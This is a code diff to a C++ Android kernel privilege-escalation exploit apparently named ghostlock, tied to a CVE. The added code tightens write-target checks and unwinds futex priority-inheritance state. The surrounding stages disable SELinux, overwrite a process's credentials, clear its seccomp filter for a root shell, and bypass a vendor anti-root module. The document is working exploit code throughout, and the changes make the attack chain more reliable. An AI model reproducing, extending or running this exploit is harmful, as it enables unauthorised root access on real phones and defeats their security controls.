@@ -59,9 +59,15 @@ namespace ghostlock::session::backend {
             int32_t leaf) {
 
             /* no attempt can move a target that is wrong by construction, and the
-             * stage belongs in the log with the address rather than the route */
-            if (!attack::in_direct_map(target)) {
-                pr_warning("%s: target 0x%016zx is outside the direct map, not attempting\n", stage, target);
+             * stage belongs in the log with the address rather than the route.
+             * pass5: classify + range check replaces the bare direct-map check —
+             * image/sprayed/proof-covered targets pass, an unproven direct-map
+             * target aborts the stage here without ever issuing a write. */
+            const attack::WriteTargetVerdict verdict = session.classify_write(
+                target, sizeof(uint64_t), session.write_proof);
+            if (!verdict.allowed) {
+                pr_warning("%s mode=abort va=%016zx class=%s reason=%s\n",
+                           stage, (size_t) target, verdict.klass, verdict.reason);
                 return false;
             }
 
@@ -119,6 +125,72 @@ namespace ghostlock::session::backend {
             chain.seccomp_ok = 0;
         }
 
+        /* pass5: the intended struct region for every child_task-derived write
+         * target (W2 cred, VR tagA/tagB, W3 flags/comm/seccomp). Every such
+         * target is child_task + a compile-time/profile-known offset, or the
+         * leaf-direction child_task - 8 arm, so coverage is exact arithmetic:
+         * [child_task - 0x10, child_task + max known offset + 0x40). An
+         * unresolvable leak yields an empty proof and everything rejects. */
+        attack::WriteTargetProof victim_task_region(uintptr_t child_task) noexcept {
+            if (child_task < 0x10) return {};
+            uintptr_t max_off = sizeof(uint64_t);
+            const uintptr_t offsets[] = {
+                static_cast<uintptr_t>(ghostlock::profile::task_cred_off()),
+                static_cast<uintptr_t>(ghostlock::profile::task_seccomp_off()),
+                static_cast<uintptr_t>(ghostlock::profile::task_comm_off()),
+                static_cast<uintptr_t>(kernel::TASK_THREAD_INFO_FLAGS_OFF),
+                static_cast<uintptr_t>(VR_TAG_B_OFF),
+            };
+            for (const uintptr_t off : offsets) {
+                if (off > max_off) max_off = off;
+            }
+            return {child_task - 0x10, 0x10 + max_off + 0x40};
+        }
+
+        /* pass5 UNWIND (H-B): after the W1 route's PI workers have joined, the
+         * race futex words can be left holding kernel PI state — the owner
+         * thread exits still holding chain_futex (threads.cpp owner tail never
+         * unlocks it) and target_futex stays locked under GL_KEEP_LOCK. The
+         * escalation stage must not start on that residual state: restore all
+         * three words to 0, their pre-exploit state. FUTEX_UNLOCK_PI on a dead
+         * owner is the kernel's own fixup path and clears the word; a word that
+         * will not read back 0 (live or recycled owner => -EPERM) means the
+         * kernel state is not provably self-consistent, and the caller must
+         * skip the escalation stage instead of proceeding. */
+        bool unwind_pi_state(ExploitSession &session) noexcept {
+            struct FutexWord {
+                const char *name;
+                uint32_t *word;
+            };
+            const FutexWord words[] = {
+                {"wait_futex", &session.race.wait_futex},
+                {"target_futex", &session.race.target_futex},
+                {"chain_futex", &session.race.chain_futex},
+            };
+            bool restored = true;
+            for (const FutexWord &fw : words) {
+                uint32_t before = *fw.word;
+                uint32_t after = before;
+                if (before != 0) {
+                    errno = 0;
+                    const long ret = support::futex_op(fw.word, FUTEX_UNLOCK_PI, 0,
+                                                       nullptr, nullptr, 0);
+                    after = *fw.word;
+                    pr_info("unwind futex=%s before=%u ret=%ld errno=%d after=%u\n",
+                            fw.name, before, ret, errno, after);
+                } else {
+                    pr_info("unwind futex=%s before=0 clean=1\n", fw.name);
+                }
+                if (after != 0) {
+                    pr_warning("unwind futex=%s stuck word=%u mode=abort "
+                               "reason=pi-word-not-restorable\n",
+                               fw.name, after);
+                    restored = false;
+                }
+            }
+            return restored;
+        }
+
         /* Spawn one victim, clear the vivo tag (when built) and write the credential.
          * Retry means the perf leak missed and the chain should respawn. */
         template <class M>
@@ -152,6 +224,10 @@ namespace ghostlock::session::backend {
             }
 
             pr_info("child_pid=%d child_task=0x%016zx\n", pipes.child(), child_task);
+            /* pass5: every W2/VR/W3 target is child_task-derived — arm the
+             * intended struct-region proof for the write funnels and the
+             * select deposit while this child is the live write subject. */
+            session.write_proof = victim_task_region(child_task);
             /* ------------------------------------------------------------------
          * vivo vr.ko anti-root per-task bypass (ported from root.c)
          * ------------------------------------------------------------------
@@ -255,6 +331,9 @@ namespace ghostlock::session::backend {
             victim::VictimContext &pipes = session.victim;
             int32_t &child_alive = chain.child_alive;
             int32_t &seccomp_ok = chain.seccomp_ok;
+            /* pass5: W3 targets are child_task-derived; re-arm the region proof
+             * (a chain round may have respawned the child since W2 set it). */
+            session.write_proof = victim_task_region(child_task);
 
             /* W3: clear the child's seccomp filter for the independent root shell
          * (adb/shell skips). fork() re-arms TIF_SECCOMP while mode != 0, so mode
@@ -298,6 +377,19 @@ namespace ghostlock::session::backend {
             uintptr_t mode_target = w3_context.leaf_to_target8
                                         ? child_task + ghostlock::profile::task_seccomp_off() - 8
                                         : child_task + ghostlock::profile::task_seccomp_off();
+
+            /* pass5: validate both W3 targets once, up front — a reject aborts
+             * the stage here instead of burning attempts on writes that must
+             * never be issued. */
+            for (const uintptr_t t : {flags_target, mode_target}) {
+                const attack::WriteTargetVerdict verdict =
+                        session.classify_write(t, sizeof(uint64_t), session.write_proof);
+                if (!verdict.allowed) {
+                    pr_warning("W3 mode=abort va=%016zx class=%s reason=%s\n",
+                               (size_t) t, verdict.klass, verdict.reason);
+                    return false;
+                }
+            }
 
             uint32_t w3_attempts = g_exploit_session.profile.w3_attempts();
             for (uint32_t attempt = 1; attempt <= w3_attempts; attempt++) {
@@ -503,6 +595,15 @@ namespace ghostlock::session::backend {
          * "<start>:<end>:<step>" (hex, inclusive start). */
         template <class M>
         Status slide_scan(ExploitSession &session, const char *spec) {
+            /* pass5: this env-gated diagnostic probes arbitrary candidate VAs
+             * by design (GL_SLIDE_SCAN names the range), so arm a
+             * whole-direct-map proof for its routes and restore the stage
+             * proof on every exit path. */
+            session.write_proof = {
+                kernel::DIRECT_MAP_BASE,
+                kernel::DIRECT_MAP_END - kernel::DIRECT_MAP_BASE};
+            auto restore_proof = support::make_scope_exit(
+                [&session]() noexcept { session.write_proof = {}; });
             const uintptr_t start = strtoull(spec, nullptr, 16);
             const char *colon = strchr(spec, ':');
             if (!colon) return 0;
@@ -632,6 +733,10 @@ namespace ghostlock::session::backend {
         /* Stage: W1 SELinux plus the middleware-specific scratch / resident repair. */
         template <class M>
         StageResult w1(ExploitSession &session) {
+            /* pass5: W1 targets are image anchors (selinux_enforcing, the
+             * empty_zero_page lock slot) — no struct-region proof applies, so
+             * the write funnels admit them only through the image span. */
+            session.write_proof = {};
             /* W1: disable SELinux before task discovery. untrusted_app may not be able
          * to read enforce while it is still enforcing, so attempt W1 regardless. */
             Status selinux_ok = attack::check_selinux_off();
@@ -741,11 +846,20 @@ namespace ghostlock::session::backend {
     Status Cve2026_43499Policy::attack_write(ExploitSession &session,
                                              const memory::WriteRequest &request,
                                              const char *desc) {
-        pr_info("=== %s === target=0x%016zx mode=%d leaf=%d\n", desc,
+        /* pass5: classify the target before anything is sprayed or routed;
+         * the write_map line carries va/len/class so a device run yields a
+         * complete write map even if the phone hangs afterwards. */
+        const attack::WriteTargetVerdict verdict = session.classify_write(
+            request.target, sizeof(uint64_t), session.write_proof);
+        pr_info("=== %s === target=0x%016zx mode=%d leaf=%d "
+                "va=%016zx len=%zu class=%s\n", desc,
                 request.target, static_cast<int32_t>(request.mode),
-                !request.preserve_child);
-        if (!attack::in_direct_map(request.target)) {
-            pr_warning("  target is outside the direct map, not writing\n");
+                !request.preserve_child, (size_t) request.target,
+                sizeof(uint64_t), verdict.klass);
+        if (!verdict.allowed) {
+            pr_warning("%s mode=abort va=%016zx class=%s reason=%s\n",
+                       desc, (size_t) request.target, verdict.klass,
+                       verdict.reason);
             return 0;
         }
 
@@ -790,6 +904,15 @@ namespace ghostlock::session::backend {
                 return StageResult::Done;
             case StageResult::Continue:
                 break;
+        }
+
+        /* pass5 UNWIND: restore the manipulated PI/futex state to its
+         * pre-exploit shape before the escalation stage (W2 cred) proceeds.
+         * If the words cannot be proven restored, skip and report instead. */
+        if (!unwind_pi_state(session)) {
+            pr_warning("escalation=skip stage=w2 mode=abort "
+                       "reason=futex-unwind-failed\n");
+            return StageResult::Failed;
         }
 
         /* W2+W3 as a retryable chain: a missed W3 write or probe can kill the
